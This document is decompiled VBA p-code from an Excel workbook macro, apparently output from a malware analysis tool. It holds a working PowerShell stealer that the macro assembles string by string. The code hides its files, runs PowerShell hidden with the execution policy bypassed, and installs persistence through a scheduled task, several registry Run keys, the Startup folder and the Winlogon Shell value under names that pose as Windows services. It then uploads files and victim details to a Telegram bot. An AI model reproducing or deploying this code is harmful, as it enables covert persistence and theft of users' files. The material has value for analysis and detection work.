+PCODE:ThisWorkbook:329                          , Decompiled      , sysObj27 = ((sysObj27 & "\' Multiple script paths for reliability") & nl)
+PCODE:ThisWorkbook:330                          , Decompiled      , sysObj27 = ((((((((((((((sysObj27 & "paths = Array(") & Chr(34)) & "\'+$ScriptPath+\'") & Chr(34)) & ", ") & Chr(34)) & "\'+$backupScript+\'") & Chr(34)) & ", ") & Chr(34)) & "\'+$backupScript2+\'") & Chr(34)) & ")") & nl)
+PCODE:ThisWorkbook:331                          , Decompiled      , sysObj27 = ((((sysObj27 & "psPath = ") & Chr(34)) & Chr(34)) & nl)
+PCODE:ThisWorkbook:332                          , Decompiled      , sysObj27 = ((sysObj27 & "For Each p In paths") & nl)
+PCODE:ThisWorkbook:333                          , Decompiled      , sysObj27 = ((sysObj27 & "  If fso.FileExists(p) Then") & nl)
+PCODE:ThisWorkbook:334                          , Decompiled      , sysObj27 = ((sysObj27 & "    psPath = p") & nl)
+PCODE:ThisWorkbook:335                          , Decompiled      , sysObj27 = ((sysObj27 & "    Exit For") & nl)
+PCODE:ThisWorkbook:336                          , Decompiled      , sysObj27 = ((sysObj27 & "  End If") & nl)
+PCODE:ThisWorkbook:337                          , Decompiled      , sysObj27 = ((sysObj27 & "Next") & nl)
+PCODE:ThisWorkbook:338                          , Decompiled      , sysObj27 = (((((sysObj27 & "If psPath <> ") & Chr(34)) & Chr(34)) & " Then") & nl)
+PCODE:ThisWorkbook:339                          , Decompiled      , sysObj27 = ((sysObj27 & "  \' Run completely hidden with no window") & nl)
+PCODE:ThisWorkbook:340                          , Decompiled      , sysObj27 = (((((((((((((sysObj27 & "  WshShell.Run ") & Chr(34)) & "powershell.exe -ExecutionPolicy Bypass -WindowStyle Hidden -NoProfile -NonInteractive -File ") & Chr(34)) & Chr(34)) & Chr(34)) & " & psPath & ") & Chr(34)) & Chr(34)) & Chr(34)) & Chr(34)) & ", 0, False") & nl)
+PCODE:ThisWorkbook:341                          , Decompiled      , sysObj27 = ((sysObj27 & "End If") & nl)
+PCODE:ThisWorkbook:342                          , Decompiled      , sysObj27 = ((sysObj27 & "\'@") & nl)
+PCODE:ThisWorkbook:343                          , Decompiled      , sysObj27 = ((sysObj27 & "    $vbsContent | Out-File $VbsPath -Encoding ASCII -Force") & nl)
+PCODE:ThisWorkbook:344                          , Decompiled      , sysObj27 = (((sysObj27 & "    (Get-Item $VbsPath -EA 0).Attributes=\'Hidden\'") & nl) & nl)
+PCODE:ThisWorkbook:346                          , Decompiled      , comment " Save backup scripts to multiple locations"
+PCODE:ThisWorkbook:347                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Save backup scripts to multiple locations") & nl)
+PCODE:ThisWorkbook:348                          , Decompiled      , sysObj27 = (((sysObj27 & "    @($backupDir,$backupDir2)|ForEach-Object") & Chr(123)) & nl)
+PCODE:ThisWorkbook:349                          , Decompiled      , sysObj27 = (((((sysObj27 & "      if(-not(Test-Path $_))") & Chr(123)) & "New-Item $_ -ItemType Directory -Force|Out-Null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:350                          , Decompiled      , sysObj27 = ((sysObj27 & "      (Get-Item $_ -EA 0).Attributes=\'Hidden\'") & nl)
+PCODE:ThisWorkbook:351                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:352                          , Decompiled      , sysObj27 = (((sysObj27 & "    if(Test-Path $ScriptPath)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:353                          , Decompiled      , sysObj27 = ((sysObj27 & "      Copy-Item $ScriptPath $backupScript -Force -EA 0") & nl)
+PCODE:ThisWorkbook:354                          , Decompiled      , sysObj27 = ((sysObj27 & "      Copy-Item $ScriptPath $backupScript2 -Force -EA 0") & nl)
+PCODE:ThisWorkbook:355                          , Decompiled      , sysObj27 = ((sysObj27 & "      (Get-Item $backupScript -EA 0).Attributes=\'Hidden\'") & nl)
+PCODE:ThisWorkbook:356                          , Decompiled      , sysObj27 = ((sysObj27 & "      (Get-Item $backupScript2 -EA 0).Attributes=\'Hidden\'") & nl)
+PCODE:ThisWorkbook:357                          , Decompiled      , sysObj27 = ((((sysObj27 & "    ") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:359                          , Decompiled      , comment " Method 1: Task Scheduler (Most Reliable) - IMPROVED: Runs at SYSTEM startup + Logon"
+PCODE:ThisWorkbook:360                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 1: Task Scheduler - Multiple triggers for reliability") & nl)
+PCODE:ThisWorkbook:361                          , Decompiled      , sysObj27 = ((sysObj27 & "    $existingTask=Get-ScheduledTask -TaskName $TaskName -EA 0") & nl)
+PCODE:ThisWorkbook:362                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Always recreate task to ensure proper configuration") & nl)
+PCODE:ThisWorkbook:363                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if($existingTask)") & Chr(123)) & "Unregister-ScheduledTask -TaskName $TaskName -Confirm:$false -EA 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:364                          , Decompiled      , sysObj27 = ((((((sysObj27 & "    $action=New-ScheduledTaskAction -Execute \'wscript.exe\' -Argument (\'//B //NoLogo ") & Chr(34)) & "\'+$VbsPath+\'") & Chr(34)) & "\')") & nl)
+PCODE:ThisWorkbook:365                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Trigger 1: At user logon") & nl)
+PCODE:ThisWorkbook:366                          , Decompiled      , sysObj27 = ((sysObj27 & "    $triggerLogon=New-ScheduledTaskTrigger -AtLogon") & nl)
+PCODE:ThisWorkbook:367                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Trigger 2: At system startup (runs before user login)") & nl)
+PCODE:ThisWorkbook:368                          , Decompiled      , sysObj27 = ((sysObj27 & "    $triggerStartup=New-ScheduledTaskTrigger -AtStartup") & nl)
+PCODE:ThisWorkbook:369                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Trigger 3: Every 15 minutes as backup (in case killed)") & nl)
+PCODE:ThisWorkbook:370                          , Decompiled      , sysObj27 = ((sysObj27 & "    $triggerDaily=New-ScheduledTaskTrigger -Once -At (Get-Date) -RepetitionInterval (New-TimeSpan -Minutes 15) -RepetitionDuration ([TimeSpan]::MaxValue)") & nl)
+PCODE:ThisWorkbook:371                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Settings: Run even on battery, restart on failure, run if missed") & nl)
+PCODE:ThisWorkbook:372                          , Decompiled      , sysObj27 = ((sysObj27 & "    $settings=New-ScheduledTaskSettingsSet -AllowStartIfOnBatteries -DontStopIfGoingOnBatteries -Hidden -StartWhenAvailable -ExecutionTimeLimit ([TimeSpan]::Zero) -RestartCount 5 -RestartInterval (New-TimeSpan -Minutes 1) -MultipleInstances IgnoreNew") & nl)
+PCODE:ThisWorkbook:373                          , Decompiled      , sysObj27 = ((sysObj27 & "    $principal=New-ScheduledTaskPrincipal -UserId $env:USERNAME -LogonType Interactive -RunLevel Highest") & nl)
+PCODE:ThisWorkbook:374                          , Decompiled      , sysObj27 = (((sysObj27 & "    Register-ScheduledTask -TaskName $TaskName -Action $action -Trigger $triggerLogon,$triggerStartup,$triggerDaily -Settings $settings -Principal $principal -Force -EA 0|Out-Null") & nl) & nl)
+PCODE:ThisWorkbook:376                          , Decompiled      , comment " Method 2: Registry Run Key (Backup) - IMPROVED: Multiple locations"
+PCODE:ThisWorkbook:377                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 2: Registry HKCU Run (Always runs at login)") & nl)
+PCODE:ThisWorkbook:378                          , Decompiled      , sysObj27 = ((sysObj27 & "    $regPath=\'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\'") & nl)
+PCODE:ThisWorkbook:379                          , Decompiled      , sysObj27 = ((((((sysObj27 & "    $regValue=\'wscript.exe //B //NoLogo ") & Chr(34)) & "\'+$VbsPath+\'") & Chr(34)) & "\'") & nl)
+PCODE:ThisWorkbook:380                          , Decompiled      , sysObj27 = ((sysObj27 & "    Set-ItemProperty -Path $regPath -Name \'WindowsSecurityHealth\' -Value $regValue -Force -EA 0") & nl)
+PCODE:ThisWorkbook:381                          , Decompiled      , sysObj27 = (((sysObj27 & "    Set-ItemProperty -Path $regPath -Name \'MicrosoftEdgeAutoUpdate\' -Value $regValue -Force -EA 0") & nl) & nl)
+PCODE:ThisWorkbook:383                          , Decompiled      , comment " Method 2b: Registry RunOnce (Extra trigger after each restart)"
+PCODE:ThisWorkbook:384                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 2b: Registry RunOnce (re-adds itself after each restart)") & nl)
+PCODE:ThisWorkbook:385                          , Decompiled      , sysObj27 = ((sysObj27 & "    $regPathOnce=\'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\'") & nl)
+PCODE:ThisWorkbook:386                          , Decompiled      , sysObj27 = (((sysObj27 & "    Set-ItemProperty -Path $regPathOnce -Name \'WinSecUpd\' -Value $regValue -Force -EA 0") & nl) & nl)
+PCODE:ThisWorkbook:388                          , Decompiled      , comment " Method 2c: Explorer Run Key (Another backup)"
+PCODE:ThisWorkbook:389                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 2c: Explorer Run (runs when Explorer starts)") & nl)
+PCODE:ThisWorkbook:390                          , Decompiled      , sysObj27 = ((sysObj27 & "    $explorerRun=\'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\'") & nl)
+PCODE:ThisWorkbook:391                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(-not(Test-Path $explorerRun))") & Chr(123)) & "New-Item $explorerRun -Force -EA 0|Out-Null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:392                          , Decompiled      , sysObj27 = (((sysObj27 & "    Set-ItemProperty -Path $explorerRun -Name \'1\' -Value $regValue -Force -EA 0") & nl) & nl)
+PCODE:ThisWorkbook:394                          , Decompiled      , comment " Method 3: Startup Folder - VBS with self-repair"
+PCODE:ThisWorkbook:395                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 3: Startup Folder - write VBS directly with self-repair") & nl)
+PCODE:ThisWorkbook:396                          , Decompiled      , sysObj27 = ((sysObj27 & "    $startupPath=[Environment]::GetFolderPath(\'Startup\')") & nl)
+PCODE:ThisWorkbook:397                          , Decompiled      , sysObj27 = ((sysObj27 & "    $shortcutPath=$startupPath+\'\\WindowsSecurityHealth.vbs\'") & nl)
+PCODE:ThisWorkbook:398                          , Decompiled      , sysObj27 = ((sysObj27 & "    $vbsContent | Out-File $shortcutPath -Encoding ASCII -Force") & nl)
+PCODE:ThisWorkbook:399                          , Decompiled      , sysObj27 = (((sysObj27 & "    (Get-Item $shortcutPath -EA 0).Attributes=\'Hidden\'") & nl) & nl)
+PCODE:ThisWorkbook:401                          , Decompiled      , comment " Method 4: Winlogon Shell Extension (Advanced - runs at Windows logon)"
+PCODE:ThisWorkbook:402                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Method 4: Shell Extension via Userinit (runs at Windows logon)") & nl)
+PCODE:ThisWorkbook:403                          , Decompiled      , sysObj27 = (((sysObj27 & "    try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:404                          , Decompiled      , sysObj27 = ((sysObj27 & "      $userinit=(Get-ItemProperty \'HKLM:\\SOFTWARE\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\' -Name Userinit -EA 0).Userinit") & nl)
+PCODE:ThisWorkbook:405                          , Decompiled      , sysObj27 = (((sysObj27 & "      if($userinit -notlike \'*WindowsSecurityHealth*\')") & Chr(123)) & nl)
+PCODE:ThisWorkbook:406                          , Decompiled      , sysObj27 = ((sysObj27 & "        # Don\'t modify system - use HKCU alternative") & nl)
+PCODE:ThisWorkbook:407                          , Decompiled      , sysObj27 = ((sysObj27 & "        $userShell=\'HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\'") & nl)
+PCODE:ThisWorkbook:408                          , Decompiled      , sysObj27 = (((((sysObj27 & "        if(-not(Test-Path $userShell))") & Chr(123)) & "New-Item $userShell -Force -EA 0|Out-Null") & Chr(125)) & nl)
+PCODE:ThisWorkbook:409                          , Decompiled      , sysObj27 = ((((((sysObj27 & "        Set-ItemProperty -Path $userShell -Name \'Shell\' -Value (\'explorer.exe,wscript.exe //B ") & Chr(34)) & "\'+$VbsPath+\'") & Chr(34)) & "\') -Force -EA 0") & nl)
+PCODE:ThisWorkbook:410                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:411                          , Decompiled      , sysObj27 = (((((((sysObj27 & "    ") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:413                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  ") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:414                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:416                          , Decompiled      , comment " Remove persistence - UPDATED"
+PCODE:ThisWorkbook:417                          , Decompiled      , sysObj27 = (((sysObj27 & "function Remove-Persistence") & Chr(123)) & nl)
+PCODE:ThisWorkbook:418                          , Decompiled      , sysObj27 = ((sysObj27 & "  Unregister-ScheduledTask -TaskName $TaskName -Confirm:$false -EA 0") & nl)
+PCODE:ThisWorkbook:419                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-ItemProperty \'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\' -Name \'WindowsSecurityHealth\' -Force -EA 0") & nl)
+PCODE:ThisWorkbook:420                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-ItemProperty \'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\' -Name \'MicrosoftEdgeAutoUpdate\' -Force -EA 0") & nl)
+PCODE:ThisWorkbook:421                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-ItemProperty \'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\RunOnce\' -Name \'WinSecUpd\' -Force -EA 0") & nl)
+PCODE:ThisWorkbook:422                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item \'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Policies\\Explorer\\Run\' -Force -EA 0") & nl)
+PCODE:ThisWorkbook:423                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-ItemProperty \'HKCU:\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\' -Name \'Shell\' -Force -EA 0") & nl)
+PCODE:ThisWorkbook:424                          , Decompiled      , sysObj27 = ((sysObj27 & "  $startupVbs=[Environment]::GetFolderPath(\'Startup\')+\'\\WindowsSecurityHealth.vbs\'") & nl)
+PCODE:ThisWorkbook:425                          , Decompiled      , sysObj27 = ((sysObj27 & "  $backupDir=$env:LOCALAPPDATA+\'\\Microsoft\\WindowsApps\\SystemCache\'") & nl)
+PCODE:ThisWorkbook:426                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item $ScriptPath,$VbsPath,$LogFile,$HashFile,$StateFile,$startupVbs -Force -EA 0") & nl)
+PCODE:ThisWorkbook:427                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item $CacheDir -Recurse -Force -EA 0") & nl)
+PCODE:ThisWorkbook:428                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item $DataDir -Recurse -Force -EA 0") & nl)
+PCODE:ThisWorkbook:429                          , Decompiled      , sysObj27 = ((sysObj27 & "  Remove-Item $backupDir -Recurse -Force -EA 0") & nl)
+PCODE:ThisWorkbook:430                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:432                          , Decompiled      , comment " ============ NETWORK FUNCTIONS ============"
+PCODE:ThisWorkbook:433                          , Decompiled      , sysObj27 = ((((((((((((sysObj27 & "function Test-Net") & Chr(123)) & "try") & Chr(123)) & "[System.Net.WebRequest]::Create(\'http://www.google.com\').GetResponse().Close();$true") & Chr(125)) & "catch") & Chr(123)) & "$false") & Chr(125)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:434                          , Decompiled      , sysObj27 = ((((((((((sysObj27 & "function Wait-Net") & Chr(123)) & "$w=0;while(-not(Test-Net)-and $w-lt 600)") & Chr(123)) & "Start-Sleep 10;$w+=10") & Chr(125)) & ";return $w-lt 600") & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:436                          , Decompiled      , comment " ============ TELEGRAM FUNCTIONS ============"
+PCODE:ThisWorkbook:437                          , Decompiled      , sysObj27 = ((((((((((((((((sysObj27 & "function Send-TG($t)") & Chr(123)) & "try") & Chr(123)) & "Invoke-RestMethod ($TgAPI+\'/sendMessage\') -Method Post -Body @") & Chr(123)) & "chat_id=$ChatID;text=$t") & Chr(125)) & "|Out-Null") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:439                          , Decompiled      , sysObj27 = (((sysObj27 & "function Send-File($path,$cap)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:440                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $path))") & Chr(123)) & "return $false") & Chr(125)) & nl)
+PCODE:ThisWorkbook:441                          , Decompiled      , sysObj27 = (((sysObj27 & "  for($i=1;$i-le $MaxRetries;$i++)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:442                          , Decompiled      , sysObj27 = (((sysObj27 & "    try") & Chr(123)) & nl)
+PCODE:ThisWorkbook:443                          , Decompiled      , sysObj27 = ((((((((((((((sysObj27 & "      $r=curl.exe -s -X POST ($TgAPI+\'/sendDocument\') -F ") & Chr(34)) & "chat_id=$ChatID") & Chr(34)) & " -F ") & Chr(34)) & "caption=$cap") & Chr(34)) & " -F ") & Chr(34)) & "document=@$path") & Chr(34)) & " 2>$null") & nl)
+PCODE:ThisWorkbook:444                          , Decompiled      , sysObj27 = (((((sysObj27 & "      if(($r|ConvertFrom-Json).ok)") & Chr(123)) & "return $true") & Chr(125)) & nl)
+PCODE:ThisWorkbook:445                          , Decompiled      , sysObj27 = ((((((sysObj27 & "    ") & Chr(125)) & "catch") & Chr(123)) & Chr(125)) & nl)
+PCODE:ThisWorkbook:446                          , Decompiled      , sysObj27 = ((sysObj27 & "    Start-Sleep 2") & nl)
+PCODE:ThisWorkbook:447                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:448                          , Decompiled      , sysObj27 = ((sysObj27 & "  return $false") & nl)
+PCODE:ThisWorkbook:449                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:451                          , Decompiled      , comment " Smart send with logging - IMPROVED with pre-cache"
+PCODE:ThisWorkbook:452                          , Decompiled      , sysObj27 = (((sysObj27 & "function Send-Smart($id,$path,$cap)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:453                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(Is-Sent $id)") & Chr(123)) & "return $true") & Chr(125)) & nl)
+PCODE:ThisWorkbook:454                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if(-not(Test-Path $path))") & Chr(123)) & "return $false") & Chr(125)) & nl)
+PCODE:ThisWorkbook:455                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:State.TotalItems++") & nl)
+PCODE:ThisWorkbook:456                          , Decompiled      , sysObj27 = ((sysObj27 & "  # PRE-CACHE: Save file to cache BEFORE attempting to send") & nl)
+PCODE:ThisWorkbook:457                          , Decompiled      , sysObj27 = ((sysObj27 & "  $ext=[System.IO.Path]::GetExtension($path)") & nl)
+PCODE:ThisWorkbook:458                          , Decompiled      , sysObj27 = ((sysObj27 & "  $cachePath=$CacheDir+\'\\\'+$id+$ext") & nl)
+PCODE:ThisWorkbook:459                          , Decompiled      , sysObj27 = ((sysObj27 & "  Copy-Item $path $cachePath -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:460                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:SentLog[$id]=\'PENDING|\'+$cap") & nl)
+PCODE:ThisWorkbook:461                          , Decompiled      , sysObj27 = ((sysObj27 & "  Save-Logs") & nl)
+PCODE:ThisWorkbook:462                          , Decompiled      , sysObj27 = ((sysObj27 & "  # Now try to send") & nl)
+PCODE:ThisWorkbook:463                          , Decompiled      , sysObj27 = (((sysObj27 & "  if(Send-File $path $cap)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:464                          , Decompiled      , sysObj27 = ((sysObj27 & "    Mark-Sent $id") & nl)
+PCODE:ThisWorkbook:465                          , Decompiled      , sysObj27 = ((sysObj27 & "    Remove-Item $cachePath -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:466                          , Decompiled      , sysObj27 = ((sysObj27 & "    return $true") & nl)
+PCODE:ThisWorkbook:467                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:468                          , Decompiled      , sysObj27 = ((sysObj27 & "  return $false") & nl)
+PCODE:ThisWorkbook:469                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:471                          , Decompiled      , comment " ============ RESUME PENDING FUNCTION - IMPROVED ============"
+PCODE:ThisWorkbook:472                          , Decompiled      , sysObj27 = (((sysObj27 & "function Resume-Pending") & Chr(123)) & nl)
+PCODE:ThisWorkbook:473                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  $pendingItems=@($global:SentLog.Keys|Where-Object") & Chr(123)) & "$global:SentLog[$_] -like \'PENDING*\'") & Chr(125)) & ")") & nl)
+PCODE:ThisWorkbook:474                          , Decompiled      , sysObj27 = (((((sysObj27 & "  if($pendingItems.Count -eq 0)") & Chr(123)) & "return 0") & Chr(125)) & nl)
+PCODE:ThisWorkbook:475                          , Decompiled      , sysObj27 = ((sysObj27 & "  $resumed=0") & nl)
+PCODE:ThisWorkbook:476                          , Decompiled      , sysObj27 = ((sysObj27 & "  $retryCount=3") & nl)
+PCODE:ThisWorkbook:477                          , Decompiled      , sysObj27 = (((sysObj27 & "  foreach($id in $pendingItems)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:478                          , Decompiled      , sysObj27 = ((sysObj27 & "    $cap=($global:SentLog[$id] -split \'\\|\',2)[1]") & nl)
+PCODE:ThisWorkbook:479                          , Decompiled      , sysObj27 = (((((sysObj27 & "    if(-not $cap)") & Chr(123)) & "$cap=$id") & Chr(125)) & nl)
+PCODE:ThisWorkbook:480                          , Decompiled      , sysObj27 = ((sysObj27 & "    # Look for cached file") & nl)
+PCODE:ThisWorkbook:481                          , Decompiled      , sysObj27 = ((sysObj27 & "    $cached=Get-ChildItem $CacheDir -Filter ($id+\'.*\') -ErrorAction SilentlyContinue|Select-Object -First 1") & nl)
+PCODE:ThisWorkbook:482                          , Decompiled      , sysObj27 = (((sysObj27 & "    if($cached -and (Test-Path $cached.FullName))") & Chr(123)) & nl)
+PCODE:ThisWorkbook:483                          , Decompiled      , sysObj27 = ((sysObj27 & "      # Try multiple times with increasing delay") & nl)
+PCODE:ThisWorkbook:484                          , Decompiled      , sysObj27 = (((sysObj27 & "      for($r=1;$r-le $retryCount;$r++)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:485                          , Decompiled      , sysObj27 = (((sysObj27 & "        if(Test-Net)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:486                          , Decompiled      , sysObj27 = (((sysObj27 & "          if(Send-File $cached.FullName $cap)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:487                          , Decompiled      , sysObj27 = ((sysObj27 & "            Mark-Sent $id") & nl)
+PCODE:ThisWorkbook:488                          , Decompiled      , sysObj27 = ((sysObj27 & "            Remove-Item $cached.FullName -Force -ErrorAction SilentlyContinue") & nl)
+PCODE:ThisWorkbook:489                          , Decompiled      , sysObj27 = ((sysObj27 & "            $resumed++") & nl)
+PCODE:ThisWorkbook:490                          , Decompiled      , sysObj27 = ((sysObj27 & "            break") & nl)
+PCODE:ThisWorkbook:491                          , Decompiled      , sysObj27 = (((sysObj27 & "          ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:492                          , Decompiled      , sysObj27 = (((sysObj27 & "        ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:493                          , Decompiled      , sysObj27 = ((sysObj27 & "        Start-Sleep ($r*5)") & nl)
+PCODE:ThisWorkbook:494                          , Decompiled      , sysObj27 = (((sysObj27 & "      ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:495                          , Decompiled      , sysObj27 = (((((sysObj27 & "    ") & Chr(125)) & "else") & Chr(123)) & nl)
+PCODE:ThisWorkbook:496                          , Decompiled      , sysObj27 = ((sysObj27 & "      # Cached file missing - mark as failed but keep in log") & nl)
+PCODE:ThisWorkbook:497                          , Decompiled      , sysObj27 = ((sysObj27 & "      $global:SentLog[$id]=\'FAILED|\'+$cap+\'|File not found\'") & nl)
+PCODE:ThisWorkbook:498                          , Decompiled      , sysObj27 = (((sysObj27 & "    ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:499                          , Decompiled      , sysObj27 = (((sysObj27 & "  ") & Chr(125)) & nl)
+PCODE:ThisWorkbook:500                          , Decompiled      , sysObj27 = ((sysObj27 & "  Save-Logs") & nl)
+PCODE:ThisWorkbook:501                          , Decompiled      , sysObj27 = ((sysObj27 & "  return $resumed") & nl)
+PCODE:ThisWorkbook:502                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:504                          , Decompiled      , comment " ============ MAIN LOGIC - IMPROVED AUTO-RESUME ============"
+PCODE:ThisWorkbook:505                          , Decompiled      , sysObj27 = ((sysObj27 & "Load-Logs") & nl)
+PCODE:ThisWorkbook:506                          , Decompiled      , sysObj27 = ((sysObj27 & "$isFirst=-not(Test-Path $VbsPath)") & nl)
+PCODE:ThisWorkbook:507                          , Decompiled      , sysObj27 = ((sysObj27 & "$isResume=$global:State.Phase -ne \'init\' -and $global:State.Phase -ne \'completed\'") & nl)
+PCODE:ThisWorkbook:508                          , Decompiled      , sysObj27 = ((sysObj27 & "$hasCompleted=$global:State.Phase -eq \'completed\'") & nl)
+PCODE:ThisWorkbook:509                          , Decompiled      , sysObj27 = (((((((sysObj27 & "$hasPending=($global:SentLog.Keys|Where-Object") & Chr(123)) & "$global:SentLog[$_] -like \'PENDING*\'") & Chr(125)) & ").Count -gt 0") & nl) & nl)
+PCODE:ThisWorkbook:511                          , Decompiled      , comment " CRITICAL: Always ensure persistence is installed on every run"
+PCODE:ThisWorkbook:512                          , Decompiled      , sysObj27 = (((sysObj27 & "Install-Persistence") & nl) & nl)
+PCODE:ThisWorkbook:514                          , Decompiled      , comment " Wait for internet with adaptive timeout"
+PCODE:ThisWorkbook:515                          , Decompiled      , sysObj27 = (((((((((((((sysObj27 & "$netTimeout=if($isFirst)") & Chr(123)) & "600") & Chr(125)) & "elseif($hasPending)") & Chr(123)) & "3600") & Chr(125)) & "else") & Chr(123)) & "1800") & Chr(125)) & nl)
+PCODE:ThisWorkbook:516                          , Decompiled      , sysObj27 = (((((sysObj27 & "$w=0;while(-not(Test-Net) -and $w -lt $netTimeout)") & Chr(123)) & "Start-Sleep 30;$w+=30") & Chr(125)) & nl)
+PCODE:ThisWorkbook:517                          , Decompiled      , sysObj27 = (((sysObj27 & "if($w -ge $netTimeout)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:518                          , Decompiled      , sysObj27 = ((sysObj27 & "  # No internet - save state and wait for next scheduled run") & nl)
+PCODE:ThisWorkbook:519                          , Decompiled      , sysObj27 = ((sysObj27 & "  $global:State.LastNetworkCheck=(Get-Date).ToString()") & nl)
+PCODE:ThisWorkbook:520                          , Decompiled      , sysObj27 = ((sysObj27 & "  Save-Logs") & nl)
+PCODE:ThisWorkbook:521                          , Decompiled      , sysObj27 = ((sysObj27 & "  Start-Sleep 300") & nl)
+PCODE:ThisWorkbook:522                          , Decompiled      , sysObj27 = ((sysObj27 & "  exit") & nl)
+PCODE:ThisWorkbook:523                          , Decompiled      , sysObj27 = (((sysObj27 & Chr(125)) & nl) & nl)
+PCODE:ThisWorkbook:525                          , Decompiled      , comment " First run - install persistence IMMEDIATELY"
+PCODE:ThisWorkbook:526                          , Decompiled      , sysObj27 = (((sysObj27 & "if($isFirst)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:527                          , Decompiled      , sysObj27 = ((sysObj27 & "  Send-TG (\'?? *TARGET ACTIVATED* ??\'+[char]10+\'User: \'+$env:USERNAME+[char]10+\'PC: \'+$env:COMPUTERNAME+[char]10+\'Time: \'+(Get-Date).ToString())") & nl)
+PCODE:ThisWorkbook:528                          , Decompiled      , sysObj27 = ((sysObj27 & "  Update-State \'started\' 0 0 0") & nl)
+PCODE:ThisWorkbook:529                          , Decompiled      , sysObj27 = ((((sysObj27 & Chr(125)) & "elseif($hasPending)") & Chr(123)) & nl)
+PCODE:ThisWorkbook:530                          , Decompiled      , sysObj27 = ((sysObj27 & "  # PRIORITY: Resume pending files FIRST before anything else") & nl)
+PCODE:ThisWorkbook:531                          , Decompiled      , sysObj27 = ((((((sysObj27 & "  $pendingCount=($global:SentLog.Keys|Where-Object") & Chr(123)) & "$global:SentLog[$_] -like \'PENDING*\'") & Chr(125)) & ").Count") & nl)
